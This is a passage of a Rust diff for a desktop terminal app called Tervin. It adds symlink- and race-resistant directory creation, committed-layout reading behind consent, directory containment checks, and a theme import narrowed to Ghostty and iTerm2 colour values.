+                made.push((parent, name_c.clone(), at.clone(), id));
+                // With nothing to compare what is opened against, the walk cannot show it
+                // goes on through what it made, so it stops here, with the record kept.
+                if let Some(e) = unread {
+                    return Err(CommandError::new(
+                        saving.code,
+                        format!(
+                            "{} could not be identified after Tervin made it ({e}). Nothing \
+                             was written.",
+                            at.display()
+                        ),
+                    ));
+                }
+                interference(WalkMoment::Made);
+            }
+            let next = open(&chain[parent], &name_c, &at)?;
+            // What was opened is what was made, or the walk would go on through a directory
+            // put at that name while Tervin's went wherever it was moved.
+            if made_as.is_some_and(|made_as| identity(&next, c".").ok() != Some(made_as)) {
+                return Err(CommandError::new(
+                    saving.code,
+                    format!(
+                        "{} was replaced after Tervin made it. Nothing was written.",
+                        at.display()
+                    ),
+                ));
+            }
+            chain.push(next);
+            // `.tervin`, asked where it is before anything is made below it.
+            if parent == 0 {
+                let real = held_directory_path(&chain[1]);
+                if !real.is_ok_and(|real| inside_tervin(root, &real)) {
+                    return Err(refuse(format!(
+                        "{} is not a directory inside the project",
+                        at.display()
+                    )));
+                }
+                interference(WalkMoment::TervinHeld);
+            }
+        }
+        Ok(())
+    })();
+
+    interference(WalkMoment::Ended);
+
+    // `.tervin` was inside when it was asked, and can have been renamed away since; the
+    // directories made after that are then outside. So every directory held below the
+    // project is asked again, and not only the last: one moved out takes what was made in
+    // it along, and the last can be moved back in on its own. A walk that failed is undone
+    // too, wherever it is, because a refused save keeps nothing it made. Each is asked on
+    // its own, so one found inside can move out for good before the next is asked, and
+    // the walk still succeeds: SECURITY.md says so rather than this sampling more.
+    let mut away = None;
+    let mut ended = None;
+    let mut asked = root.to_path_buf();
+    for (dir, name) in chain[1..].iter().zip(below_root) {
+        asked.push(name);
+        match held_directory_path(dir) {
+            Ok(real) if inside_tervin(root, &real) => {
+                ended = Some(real);
+                interference(WalkMoment::Sampled);
+            }
+            place => {
+                away = Some((asked, place));
+                break;
+            }
+        }
+    }
+    let why = match away {
+        Some((asked, Err(e))) => format!("{} could not be found again ({e})", asked.display()),
+        Some((asked, Ok(real))) => format!(
+            "{} is now {}, outside the project's .tervin/",
+            asked.display(),
+            real.display()
+        ),
+        None => {
+            let refused = match (walked, ended) {
+                (Err(e), _) => e,
+                (Ok(()), Some(real)) => {
+                    let resolved = real.join(target.file_name().unwrap_or_default());
+                    let link = std::fs::symlink_metadata(&resolved)
+                        .is_ok_and(|m| m.file_type().is_symlink());
+                    if !link {
+                        return Ok(resolved);
+                    }
+                    refuse(format!("{handle} is a symbolic link"))
+                }
+                // A walk that held nothing below the project ended nowhere under `.tervin`.
+                (Ok(()), None) => outside(),
+            };
+            // Nothing was made and nothing moved, so the refusal is the whole account.
+            if made.is_empty() {
+                return Err(refused);
+            }
+            refused
+                .message
+                .trim_end_matches(" Nothing was written.")
+                .trim_end_matches('.')
+                .to_string()
+        }
+    };
+
+    // Removed by name, so each is first checked to still be the directory that was made,
+    // and one that is not is left alone. A swap between that check and `unlinkat`, or
+    // between `mkdirat` and the `fstatat` that recorded it, is not closed, because there
+    // is no call that removes by inode; `AT_REMOVEDIR` removes only an empty directory, so
+    // what such a swap can cost is one empty directory per removal attempted. It is also
+    // why a removal is reported as the name it emptied and not as the directory made.
+    let mut removed = Vec::new();
+    let mut unremoved = Vec::new();
+    for (parent, name_c, asked, made_as) in made.iter().rev() {
+        let parent = &chain[*parent];
+        // Named where the directory it was made in is now, which is where the name is
+        // checked and removed: `.tervin`, or any directory above this one, can have moved.
+        let path = held_directory_path(parent).map_or_else(
+            |_| asked.clone(),
+            |dir| dir.join(std::ffi::OsStr::from_bytes(name_c.to_bytes())),
+        );
+        let result = match made_as {
+            Err(e) => Err(format!("it could not be identified when it was made: {e}")),
+            Ok(made_as) => match identity(parent, name_c) {
+                Err(e) => Err(format!("it could not be identified again: {e}")),
+                Ok(now) if now != *made_as => Err(
+                    "that name now holds something Tervin did not make, which was left \
+                     alone; the directory Tervin made there may still exist elsewhere"
+                        .to_string(),
+                ),
+                Ok(_) => {
+                    interference(WalkMoment::Removing);
+                    // SAFETY: `parent` is open and `name_c` is a NUL-terminated string
+                    // that outlives the call.
+                    retrying(|| unsafe {
+                        libc::unlinkat(parent.as_raw_fd(), name_c.as_ptr(), libc::AT_REMOVEDIR)
+                    })
+                    .map(drop)
+                    .map_err(|e| e.to_string())
+                }
+            },
+        };
+        match result {
+            Ok(()) => removed.push(path.display().to_string()),
+            Err(why) => unremoved.push(format!("{} ({why})", path.display())),
+        }
+    }
+    let mut left = Vec::new();
+    if !unremoved.is_empty() {
+        left.push(format!(
+            "Tervin left these directories it had made, which may still exist: {}",
+            unremoved.join("; ")
+        ));
+    }
+    if !removed.is_empty() {
+        left.push(format!(
+            "Tervin removed the empty directory at {}, each after finding there the device \
+             and inode it read just after making one; another empty directory swapped in at \
+             that name before that read, or before the removal, is removed in its place, so \
+             the directory Tervin made there may still exist elsewhere",
+            removed.join(", ")
+        ));
+    }
+    if left.is_empty() {
+        left.push("Tervin had made no directories".to_string());
+    }
+    Err(CommandError::new(
+        saving.code,
+        format!("{why}. {}. Nothing was written.", left.join(". ")),
     ))
+}
+
+/// The moments in [`tervin_directory_inside_after`] at which a test acts as another
+/// process would.
+pub(crate) enum WalkMoment {
+    /// `.tervin` is held and was found inside the project, and nothing is made below it.
+    TervinHeld,
+    /// `mkdirat` has just made a directory, and nothing has looked at its name yet.
+    Unrecorded,
+    /// The walk has just made a directory and recorded what is at its name, and not
+    /// opened it.
+    Made,
+    /// The walk has stopped, finished or not, and has not asked where it ended.
+    Ended,
+    /// The final check has found one held directory inside `.tervin/`, and has not asked
+    /// about the next.
+    Sampled,
+    /// The cleanup has found at a name the identity it recorded there, and has not
+    /// removed it.
+    Removing,
+}
+
+#[cfg(not(any(target_os = "macos", target_os = "linux")))]
+pub(crate) fn tervin_directory_inside_after(
+    _root: &Path,
+    target: &Path,
+    _handle: &str,
+    _saving: Saving,
+    _interference: impl FnMut(WalkMoment),
+) -> Result<PathBuf> {
+    Err(confined_writes_unbuilt(target))
+}
+
+/// Whether a resolved `path` is inside this project's `.tervin/`, and `.tervin/` inside
+/// the project.
+///
+/// Both halves, because `.tervin` can itself be a link: resolved, it is then wherever
+/// the link says, and only the project root is a name the repository does not control.
+/// A path that cannot be resolved is not shown to be inside, so it is not.
+fn inside_tervin(root: &Path, path: &Path) -> bool {
+    let dir = root.join(block_engine::workspace_dir::DIR_NAME);
+    match (dir.canonicalize(), root.canonicalize()) {
+        (Ok(dir), Ok(root)) => path.starts_with(dir) && path.starts_with(root),
+        _ => false,
+    }
+}
+
+/// Whether `held`, the `fstat` of the directory a save holds, is the directory `names` reach
+/// below the project root, by device and inode.
+///
+/// By identity and not by spelling, because the kernel names a directory as it is spelled
+/// on disk and a case-insensitive volume, macOS's default, opens a committed
+/// `.tervin/Specs` for `.tervin/specs`: comparing the two names refused the one save meant
+/// for that directory (T034's code review, item 2). The fixed directory is reached from the
+/// resolved root one name at a time, each opened refusing a link, so the root is still the
+/// one name the repository does not control and a link below it, `.tervin` swapped for one
+/// included, still reaches nothing. The held side is the descriptor's own `fstat` and not a
+/// name: a name the kernel gave a moment before can reach another directory by the time it
+/// is read, through a link put at one of its ancestors meanwhile, and asked about by name the
+/// decoy matched itself (pane-and-file-writes review round 3, finding 2). Each call walks the
+/// fixed names again, so it answers where the held directory is at that moment: a sample, as
+/// before, of a directory that is now the one written to.
+#[cfg(any(target_os = "macos", target_os = "linux"))]
+pub(crate) fn is_directory_below(root: &Path, names: &[&str], held: &std::fs::Metadata) -> bool {
+    use std::os::unix::ffi::OsStrExt;
+    use std::os::unix::fs::MetadataExt;
+
+    let fixed = (|| {
+        let root = root.canonicalize().ok()?;
+        let root_c = std::ffi::CString::new(root.as_os_str().as_bytes()).ok()?;
+        let mut dir = open_directory(None, &root_c).ok()?;
+        for name in names {
+            dir = open_directory(Some(&dir), &std::ffi::CString::new(*name).ok()?).ok()?;
+        }
+        std::fs::File::from(dir).metadata().ok()
+    })();
+    fixed.is_some_and(|fixed| {
+        held.is_dir() && (held.dev(), held.ino()) == (fixed.dev(), fixed.ino())
+    })
+}
+
+/// Nowhere to hold a directory, so nothing is shown to be the one asked for.
+#[cfg(not(any(target_os = "macos", target_os = "linux")))]
+pub(crate) fn is_directory_below(_root: &Path, _names: &[&str], _held: &std::fs::Metadata) -> bool {
+    false
 }
 
 /// The file a notebook handle names, checked component by component.
@@ -9283,6 +16122,256 @@ fn workflow_in<'a>(
                 format!(".tervin/ has no workflow at {path}."),
             )
         })
+}
+
+// ============================================================ committed layouts
+
+/// A committed layout's text, as `workspace_layout_read` hands it to the window.
+///
+/// Rust parses no pane: the window's `fromCommitted` is the one reader of a committed
+/// layout's panes, for the reason `workspace_dir.rs`'s `LayoutHeader` gives.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+pub struct CommittedLayout {
+    /// The bytes discovery hashed into `digest`, from the same read.
+    pub text: String,
+    /// The canonical repository root the read was made under.
+    pub root: PathBuf,
+    /// The digest consent was checked against, so a second read can be compared.
+    pub digest: String,
+}
+
+/// The core of [`workspace_layout_read`]: the text of a listed layout, if consent covers it.
+///
+/// `found` is the one discovery this request made, and it is taken as an argument so the
+/// text returned is the text that discovery hashed: consent is checked against
+/// `found.digest`, `path` is matched against `found`'s own layouts and never joined onto
+/// the filesystem, and the text comes from the `Found` that read produced. Nothing here
+/// opens the file, so a rewrite, a growth or a link swapped in after discovery cannot
+/// reach the answer (spec 051 review round 1, (a)2).
+pub fn committed_layout(
+    store: &block_engine::Store,
+    root: &Path,
+    found: &block_engine::Workspace,
+    path: &str,
+) -> std::result::Result<CommittedLayout, CommandError> {
+    require_enabled(store, root, &found.digest)?;
+    let relative = |p: &Path| {
+        p.strip_prefix(&found.root)
+            .unwrap_or(p)
+            .to_string_lossy()
+            .to_string()
+    };
+    if let Some(problem) = found
+        .problems
+        .iter()
+        .find(|p| p.member == block_engine::Member::Layout && relative(&p.path) == path)
+    {
+        return Err(CommandError::new("layout_unusable", problem.sentence()));
+    }
+    let header = found
+        .of(block_engine::Member::Layout)
+        .find(|e| relative(&e.path) == path)
+        .and_then(|e| match &e.document {
+            block_engine::Document::Layout(header) => Some(header),
+            _ => None,
+        })
+        .ok_or_else(|| {
+            CommandError::new(
+                "no_such_layout",
+                format!(".tervin/ has no layout at {path}."),
+            )
+        })?;
+    Ok(CommittedLayout {
+        text: header.text.clone(),
+        root: root.canonicalize().map_err(|e| {
+            CommandError::new(
+                "no_such_path",
+                format!("{} cannot be read: {e}", root.display()),
+            )
+        })?,
+        digest: found.digest.clone(),
+    })
+}
+
+/// Return the text of `.tervin/layouts/<path>` as discovery read it, behind the
+/// directory's consent.
+///
+/// Discovery and then [`committed_layout`], with nothing between: the file is read once,
+/// by discovery, and what consent was checked against is what comes back. Opens no pane
+/// and types nothing; the window reviews the text and opens only what its review drew.
+#[tauri::command]
+pub async fn workspace_layout_read(
+    state: State<'_, Arc<AppState>>,
+    path: String,
+) -> Result<CommittedLayout> {
+    let root = state.project_root();
+    let store = state.store.clone();
+    blocking(move || {
+        let found = block_engine::workspace_dir::discover(&root);
+        committed_layout(&store, &root, &found, &path)
+    })
+    .await
+}
+
+/// Most directories one `workspace_layout_dirs` request may ask about.
+///
+/// The window sends one per pane, and T041's design (not built yet) refuses a committed
+/// layout opening more than 32 panes whole before anything is asked, so a longer list is
+/// not one its reader will send. Bounded here as well, because the host does not take
+/// that on trust.
+pub const MAX_LAYOUT_DIRS: usize = 32;
+
+/// Longest directory string answered, in bytes.
+///
+/// `PATH_MAX` on Linux; macOS's is 1024. A longer string cannot name a directory on either,
+/// so it is refused before it is joined or looked up.
+pub const MAX_LAYOUT_DIR_BYTES: usize = 4096;
+
+/// Why a directory a committed layout names does not open where it says.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
+#[serde(rename_all = "snake_case")]
+pub enum DirectoryRefusal {
+    /// Absolute, empty or holding a NUL: refused without touching the disk.
+    NotRelative,
+    /// Past [`MAX_LAYOUT_DIR_BYTES`]: refused without touching the disk.
+    TooLong,
+    /// Nothing is there, or it could not be resolved.
+    Missing,
+    /// It resolves to something that is not a directory.
+    NotADirectory,
+    /// It resolves outside the repository; the sentence names where.
+    Outside,
+}
+
+/// Where one directory a committed layout names would open.
+///
+/// Untagged, so the window reads `{ written, resolved }` or `{ written, refused,
+/// sentence }`, the shape `fromCommitted` takes.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+#[serde(untagged)]
+pub enum DirectoryAnswer {
+    /// A directory inside the repository, canonicalised.
+    Resolved { written: String, resolved: PathBuf },
+    /// Anything else, with the review's sentence.
+    Refused {
+        written: String,
+        refused: DirectoryRefusal,
+        sentence: String,
+    },
+}
+
+/// The answers to one `workspace_layout_dirs` request, and the root they were made against.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize)]
+pub struct DirectoryAnswers {
+    pub root: PathBuf,
+    pub answers: Vec<DirectoryAnswer>,
+}
+
+/// The core of [`workspace_layout_dirs`]: where each of `dirs` leads under `root`.
+///
+/// One answer per string, in order. Joined onto the root and canonicalised, so `..` and a
+/// link out of the repository are one case and not one caught and one waved through;
+/// answered `resolved` only for a directory inside the canonical root. A bounded
+/// observation, not a capability: the spawn that follows changes directory by path, so a
+/// link swapped in after this answer is followed, and the review says the directory was
+/// "resolved and contained at the last check before the shell starts", no more.
+pub fn committed_directories(
+    root: &Path,
+    dirs: &[String],
+) -> std::result::Result<Vec<DirectoryAnswer>, CommandError> {
+    if dirs.len() > MAX_LAYOUT_DIRS {
+        return Err(CommandError::new(
+            "too_many_directories",
+            format!(
+                "A committed layout names at most {MAX_LAYOUT_DIRS} directories, one per pane; \
+                 this asked about {}.",
+                dirs.len()
+            ),
+        ));
+    }
+    let canonical_root = root.canonicalize().map_err(|e| {
+        CommandError::new(
+            "no_such_path",
+            format!("{} cannot be read: {e}", root.display()),
+        )
+    })?;
+    Ok(dirs
+        .iter()
+        .map(|written| answer_directory(&canonical_root, written))
+        .collect())
+}
+
+/// One answer of [`committed_directories`], against a root already canonicalised.
+fn answer_directory(root: &Path, written: &str) -> DirectoryAnswer {
+    let refuse = |refused: DirectoryRefusal, sentence: String| DirectoryAnswer::Refused {
+        written: written.to_string(),
+        refused,
+        sentence,
+    };
+    if written.len() > MAX_LAYOUT_DIR_BYTES {
+        return refuse(
+            DirectoryRefusal::TooLong,
+            format!(
+                "A directory of {} bytes is longer than any path can be, so it was not looked up.",
+                written.len()
+            ),
+        );
+    }
+    if written.is_empty() || written.contains('\0') || Path::new(written).is_absolute() {
+        return refuse(
+            DirectoryRefusal::NotRelative,
+            format!("{written:?} is not a directory relative to the repository, so it was not looked up."),
+        );
+    }
+    let resolved = match root.join(written).canonicalize() {
+        Ok(resolved) => resolved,
+        Err(e) => {
+            return refuse(
+                DirectoryRefusal::Missing,
+                format!("{written} is not in this checkout: {e}."),
+            )
+        }
+    };
+    if !resolved.starts_with(root) {
+        return refuse(
+            DirectoryRefusal::Outside,
+            format!(
+                "{written} leads to {}, which is outside the repository.",
+                resolved.display()
+            ),
+        );
+    }
+    if !resolved.is_dir() {
+        return refuse(
+            DirectoryRefusal::NotADirectory,
+            format!("{written} is not a directory."),
+        );
+    }
+    DirectoryAnswer::Resolved {
+        written: written.to_string(),
+        resolved,
+    }
+}
+
+/// Say where each directory a committed layout names leads, in the open project.
+///
+/// Not behind consent: it says where a directory in the open project leads, which
+/// `fs_list_dir` already says, destination included; it returns no file contents, opens no
+/// pane and types nothing (review round 2, question c).
+#[tauri::command]
+pub async fn workspace_layout_dirs(
+    state: State<'_, Arc<AppState>>,
+    dirs: Vec<String>,
+) -> Result<DirectoryAnswers> {
+    let root = state.project_root();
+    blocking(move || {
+        let answers = committed_directories(&root, &dirs)?;
+        Ok(DirectoryAnswers {
+            root: root.canonicalize()?,
+            answers,
+        })
+    })
+    .await
 }
 
 /// The section an export with output appends, and how many runs each half of it holds.
@@ -9668,18 +16757,29 @@ pub(crate) fn contained_by(path: &Path, project_root: &Path, home: Option<&Path>
 /// Whether `path` is inside a worktree Tervin cut for a Thread.
 ///
 /// `worktrees` comes from [`AppState::worktree_roots`], which holds only checkouts
-/// this process created and has not removed. That is the entire grant: a Thread's
+/// Tervin created and has not removed. That is the entire grant: a Thread's
 /// work is outside the project by design, and this is how a question about it is
 /// answered without also answering questions about the rest of the disk.
 ///
 /// Canonicalised the same way [`contained_by`] canonicalises, and for the same
 /// reason — a temporary directory on macOS is reached through `/var`, which is a
-/// symlink to `/private/var`.
+/// symlink to `/private/var`. A root that is itself a link is not one Tervin cut: an agent
+/// can put one in the place of its own checkout, and it would grant wherever it leads.
 fn inside_a_thread_worktree(path: &Path, worktrees: &[PathBuf]) -> bool {
     worktrees
         .iter()
+        .filter(|root| !root.is_symlink())
         .filter_map(|root| root.canonicalize().ok())
         .any(|root| path.starts_with(root))
+}
+
+/// Whether a resolved `path` is in the open project or a Thread's worktree.
+///
+/// The one answer [`confined_to_project`] gives about a path somebody named and
+/// [`replace_beside`] gives about the directory it is holding, so the check before a
+/// write and the check at it cannot come to disagree.
+fn inside_project(path: &Path, project_root: &Path, thread_worktrees: &[PathBuf]) -> bool {
+    contained_by(path, project_root, None) || inside_a_thread_worktree(path, thread_worktrees)
 }
 
 /// Resolve a directory the webview asked about, refusing anything outside the project.
@@ -9708,7 +16808,7 @@ fn inside_a_thread_worktree(path: &Path, worktrees: &[PathBuf]) -> bool {
 /// itself created and still holds in [`AppState::worktrees`] — the registry, never the
 /// shape of the path. `worktrees_dir()` is a directory anyone can name a child of, and
 /// "it looks like one of ours" is a check the caller can satisfy by typing.
-fn confined_to_project(
+pub(crate) fn confined_to_project(
     requested: Option<String>,
     project_root: &Path,
     thread_worktrees: &[PathBuf],
@@ -9724,9 +16824,7 @@ fn confined_to_project(
         )
     })?;
 
-    if !contained_by(&resolved, project_root, None)
-        && !inside_a_thread_worktree(&resolved, thread_worktrees)
-    {
+    if !inside_project(&resolved, project_root, thread_worktrees) {
         // The resolved path is named whenever it differs, for the reason the open
         // prompt names it: when a link is involved, it is the only string in the
         // exchange that says where the request actually went.
@@ -9769,6 +16867,21 @@ pub(crate) fn first_line(text: &str) -> String {
         line.chars().take(80).collect::<String>() + "…"
     } else {
         line.to_string()
+    }
+}
+
+/// A held action as the banner and the menu bar extra list it: its first line, and a mark
+/// when that line is not all of it (#260).
+///
+/// Neither surface approves, so this is a label rather than a consent; the mark is what
+/// stops a multi-line action reading as the one command it begins with.
+pub(crate) fn approval_label(action: &str) -> String {
+    let first = first_line(action);
+    match action.lines().count().saturating_sub(1) {
+        0 if action.contains(['\n', '\r']) => format!("{first} (continues)"),
+        0 => first,
+        1 => format!("{first} (+1 more line)"),
+        more => format!("{first} (+{more} more lines)"),
     }
 }
 
@@ -9909,13 +17022,228 @@ fn looks_like_a_theme(document: &serde_json::Value) -> bool {
     named && tabled && flat
 }
 
+/// `#rrggbb`, the one spelling of a colour the two foreign readers in `theme-file.ts` take.
+fn hex_colour(value: &str) -> bool {
+    value.len() == 7 && value.starts_with('#') && value[1..].bytes().all(|b| b.is_ascii_hexdigit())
+}
+
+/// The colour keys besides `palette` that `readGhosttyTheme` accepts.
+const GHOSTTY_KEYS: [&str; 6] = [
+    "background",
+    "foreground",
+    "cursor-color",
+    "cursor-text",
+    "selection-background",
+    "selection-foreground",
+];
+
+/// A Ghostty theme's colour lines and nothing else, or None when it is not one.
+///
+/// Every line blank, a comment, or `key = colour` for a colour key `readGhosttyTheme`
+/// accepts, so an ssh key, an `.env` or a whole Ghostty config is refused here. What is
+/// returned is rebuilt from the colours alone, so a comment or anything else on a line the
+/// check skipped never reaches the webview (review of #574).
+fn ghostty_colours(text: &str) -> Option<String> {
+    let mut kept = String::new();
+    for line in text.lines().map(str::trim) {
+        if line.is_empty() || line.starts_with('#') {
+            continue;
+        }
+        let (key, value) = line.split_once('=')?;
+        let (key, value) = (key.trim(), value.trim());
+        if key == "palette" {
+            let (index, colour) = value.split_once('=')?;
+            let (index, colour) = (index.trim(), colour.trim());
+            let numbered =
+                (1..=2).contains(&index.len()) && index.bytes().all(|b| b.is_ascii_digit());
+            if !numbered || !hex_colour(colour) {
+                return None;
+            }
+            kept.push_str(&format!("palette = {index}={colour}\n"));
+        } else if GHOSTTY_KEYS.contains(&key) && hex_colour(value) {
+            kept.push_str(&format!("{key} = {value}\n"));
+        } else {
+            return None;
+        }
+    }
+    (!kept.is_empty()).then_some(kept)
+}
+
+/// Ghostty options a config often sets: the only keys a refusal repeats.
+///
+/// A fixed list, because a key is text from the file, and one spelled like an option can
+/// still be a token (`sk-live-1234 = x`, review round 1) that must not reach the webview.
+const GHOSTTY_OPTIONS: [&str; 34] = [
+    "adjust-cell-height",
+    "background-blur",
+    "background-opacity",
+    "bold-is-bright",
+    "clipboard-read",
+    "clipboard-write",
+    "command",
+    "config-file",
+    "confirm-close-surface",
+    "copy-on-select",
+    "cursor-style",
+    "cursor-style-blink",
+    "font-family",
+    "font-feature",
+    "font-size",
+    "font-style",
+    "keybind",
+    "macos-option-as-alt",
+    "macos-titlebar-style",
+    "minimum-contrast",
+    "mouse-hide-while-typing",
+    "quit-after-last-window-closed",
+    "scrollback-limit",
+    "shell-integration",
+    "shell-integration-features",
+    "term",
+    "theme",
+    "unfocused-split-opacity",
+    "window-decoration",
+    "window-padding-x",
+    "window-padding-y",
+    "window-save-state",
+    "window-theme",
+    "working-directory",
+];
+
+/// What a Ghostty file sets that is not a colour, when the rest of it is a theme.
+///
+/// So a whole Ghostty config is refused by what stopped it (#337) rather than as "not a
+/// theme": the first such key when [`GHOSTTY_OPTIONS`] holds it, its line number when not.
+/// Only for a lowercase `key-name`, as Ghostty spells every option, in a file that also sets
+/// a colour key, so an `.env` or an ssh key still gets the sentence that says nothing of it.
+fn ghostty_stray_option(text: &str) -> Option<String> {
+    let mut colour = false;
+    let mut stray = None;
+    for (at, line) in text.lines().map(str::trim).enumerate() {
+        if line.is_empty() || line.starts_with('#') {
+            continue;
+        }
+        let key = line.split_once('=')?.0.trim();
+        let option = (1..=64).contains(&key.len())
+            && key.starts_with(|c: char| c.is_ascii_lowercase())
+            && key
+                .bytes()
+                .all(|b| b.is_ascii_lowercase() || b.is_ascii_digit() || b == b'-');
+        if key == "palette" || GHOSTTY_KEYS.contains(&key) {
+            colour = true;
+        } else if !option {
+            return None;
+        } else if stray.is_none() {
+            stray = Some(if GHOSTTY_OPTIONS.contains(&key) {
+                format!("sets {key}, which is not a colour")
+            } else {
+                format!("sets something other than a colour on line {}", at + 1)
+            });
+        }
+    }
+    stray.filter(|_| colour)
+}
+
+/// Whether `key` names one of the colours iTerm2 writes into a scheme, in either of the
+/// light and dark variants it can also write.
+fn iterm_colour_key(key: &str) -> bool {
+    const NAMED: [&str; 13] = [
+        "Background",
+        "Foreground",
+        "Bold",
+        "Cursor",
+        "Cursor Text",
+        "Cursor Guide",
+        "Selection",
+        "Selected Text",
+        "Link",
+        "Badge",
+        "Tab",
+        "Underline",
+        "Match Background",
+    ];
+    let key = key
+        .strip_suffix(" (Light)")
+        .or_else(|| key.strip_suffix(" (Dark)"))
+        .unwrap_or(key);
+    let Some(name) = key.strip_suffix(" Color") else {
+        return false;
+    };
+    match name.strip_prefix("Ansi ") {
+        Some(n) => (1..=2).contains(&n.len()) && n.parse::<u8>().is_ok_and(|n| n < 16),
+        None => NAMED.contains(&name),
+    }
+}
+
+/// An iTerm2 colour scheme rebuilt from its colours alone, or None when it is not one.
+///
+/// Parsed rather than matched, because a property list can spell one value several ways and
+/// a pattern over its text would be a second, weaker parser. Every entry must be a colour
+/// iTerm2 names, holding red, green and blue numbers and nothing but those, alpha and a short
+/// colour space name, so iTerm2's whole preferences file is refused. The answer is the parsed
+/// dictionary written out again, so a comment or a value a duplicate key overwrote never
+/// reaches the webview (review of #574).
+///
+/// The nesting is bounded before the parse, because a parsed value is dropped recursively and
+/// arrays nested a few hundred thousand deep fit under the size cap. A scheme is a plist, a
+/// dictionary and a dictionary in it, and holds no array.
+fn itermcolors_colours(text: &str) -> Option<String> {
+    if text.contains("<array") {
+        return None;
+    }
+    let mut depth = 0usize;
+    for (at, _) in text.match_indices('<') {
+        let rest = &text[at..];
+        if rest.starts_with("</dict") {
+            depth = depth.saturating_sub(1);
+        } else if rest.starts_with("<dict") && !rest.starts_with("<dict/") {
+            depth += 1;
+            if depth > 2 {
+                return None;
+            }
+        }
+    }
+    let Ok(plist::Value::Dictionary(top)) = plist::Value::from_reader_xml(text.as_bytes()) else {
+        return None;
+    };
+    let component = |(key, value): (&String, &plist::Value)| match key.as_str() {
+        "Red Component" | "Green Component" | "Blue Component" | "Alpha Component" => {
+            value.as_real().is_some() || value.as_signed_integer().is_some()
+        }
+        "Color Space" => value.as_string().is_some_and(|space| {
+            space.len() <= 32 && space.bytes().all(|b| b.is_ascii_alphanumeric())
+        }),
+        _ => false,
+    };
+    let colours = !top.is_empty()
+        && top.iter().all(|(key, value)| {
+            iterm_colour_key(key)
+                && value.as_dictionary().is_some_and(|colour| {
+                    ["Red Component", "Green Component", "Blue Component"]
+                        .iter()
+                        .all(|c| colour.contains_key(c))
+                        && colour.iter().all(component)
+                })
+        });
+    if !colours {
+        return None;
+    }
+    let mut written = Vec::new();
+    plist::Value::Dictionary(top)
+        .to_writer_xml(&mut written)
+        .ok()?;
+    String::from_utf8(written).ok()
+}
+
 /// Read a theme file the user picked, and return it only if it is one.
 ///
 /// The narrowing is the whole point of the command existing. Handing back whatever bytes
 /// are at a path would put a general "read any file" primitive on the webview's side of
 /// the boundary, which is a far wider grant than importing a theme needs — so the text
-/// comes back only when it parses as JSON shaped like a theme. Pointed at an ssh key or
-/// an `.env`, this returns an error naming the file and never a byte of its contents.
+/// comes back only when it parses as JSON shaped like a theme, or is one of the two
+/// foreign formats, rebuilt from their colours alone: [`ghostty_colours`] and
+/// [`itermcolors_colours`]. Pointed at an ssh key or an `.env`, this returns an error
+/// naming the file and never a byte of its contents.
 ///
 /// Not a claim about a hostile webview, for the reason [`open_path`] states about
 /// itself: anything that can call this can call it again with another path. What it
@@ -9953,12 +17281,30 @@ fn read_theme_file(path: &Path) -> Result<String> {
             format!("{} cannot be read as text: {e}", path.display()),
         )
     })?;
-    let document: serde_json::Value = serde_json::from_str(&text).map_err(|e| {
-        CommandError::new(
+    // Not JSON: the two formats other terminals write, each held to colours alone (#574).
+    let Ok(document) = serde_json::from_str::<serde_json::Value>(&text) else {
+        if let Some(colours) = ghostty_colours(&text).or_else(|| itermcolors_colours(&text)) {
+            return Ok(colours);
+        }
+        if let Some(stray) = ghostty_stray_option(&text) {
+            return Err(CommandError::new(
+                "not_a_theme",
+                format!(
+                    "{} {stray}. Only a Ghostty theme holding nothing but its colours is read, \
+                     so a whole config is refused rather than half used.",
+                    path.display()
+                ),
+            ));
+        }
+        return Err(CommandError::new(
             "not_a_theme",
-            format!("{} is not a theme file: {e}", path.display()),
-        )
-    })?;
+            format!(
+                "{} is not a theme file: Tervin reads its own palette files, Ghostty themes \
+                 and iTerm2 .itermcolors schemes.",
+                path.display()
+            ),
+        ));
+    };
     if !looks_like_a_theme(&document) {
         return Err(CommandError::new(
             "not_a_theme",
@@ -9987,122 +17333,6 @@ pub async fn theme_export(theme: String) -> Result<String> {
 #[tauri::command]
 pub async fn theme_import(path: String) -> Result<String> {
     blocking(move || read_theme_file(Path::new(&path))).await
-}
-
-/// Read the sixteen ANSI colours out of a `.terminal` file exported from Terminal.app.
-///
-/// The whole read is `session_manager`'s: the same size cap and the same colour-space
-/// rules the onboarding palette survey lives by, so the theme editor and the survey
-/// cannot come to read the same file differently. A refusal comes back as data rather
-/// than as a command error, because it is an answer the editor shows — "this palette is
-/// in Generic RGB" is something the user acts on, not a failure of the command.
-#[tauri::command]
-pub async fn theme_import_terminal(path: String) -> Result<session_manager::PaletteImport> {
-    blocking(move || {
-        Ok(session_manager::palette::read_terminal_file(Path::new(
-            &path,
-        )))
-    })
-    .await
-}
-
-/// The most of an image the palette generator will read.
-///
-/// 24 MiB, because the biggest thing anyone reasonably points this at is a photograph
-/// straight off a modern phone — a 48-megapixel HEIC re-saved as JPEG sits well under
-/// 20 — and the bytes cross the IPC boundary base64-encoded, so the cap is also a bound
-/// on a ~32 MiB message. A file over it is far more likely to be a video or a RAW than
-/// a picture somebody wants a colour scheme from, and the refusal says so.
-const MAX_THEME_IMAGE: u64 = 24 << 20;
-
-/// What the palette generator gets back: the image, ready to become a data URL.
-#[derive(Debug, Serialize)]
-pub struct ThemeImage {
-    /// The MIME type the extension declared, for the data URL.
-    pub mime: String,
-    /// The file, base64-encoded.
-    pub base64: String,
-}
-
-/// The body of [`theme_image`], reachable by a test the way [`read_theme_file`] is:
-/// the bounds are the whole of the security argument, and a bound only a
-/// `#[tauri::command]` could reach is one no test can drive.
-fn read_theme_image(path: &Path) -> Result<ThemeImage> {
-    // The formats a WKWebView decodes natively. HEIC is deliberately absent even
-    // though macOS could: WebKit's support for it is per-version, and a button that
-    // works on one machine and silently fails on another is the control DESIGN.md
-    // rejects — the refusal names the formats instead.
-    let mime = match path
-        .extension()
-        .and_then(|e| e.to_str())
-        .map(str::to_ascii_lowercase)
-        .as_deref()
-    {
-        Some("png") => "image/png",
-        Some("jpg") | Some("jpeg") => "image/jpeg",
-        Some("gif") => "image/gif",
-        Some("webp") => "image/webp",
-        Some("bmp") => "image/bmp",
-        _ => {
-            return Err(CommandError::new(
-                "not_an_image",
-                format!(
-                    "{} is not an image Tervin can read for a palette. It reads \
-                     .png, .jpg, .jpeg, .gif, .webp and .bmp.",
-                    path.display()
-                ),
-            ))
-        }
-    };
-    let metadata = std::fs::metadata(path).map_err(|e| {
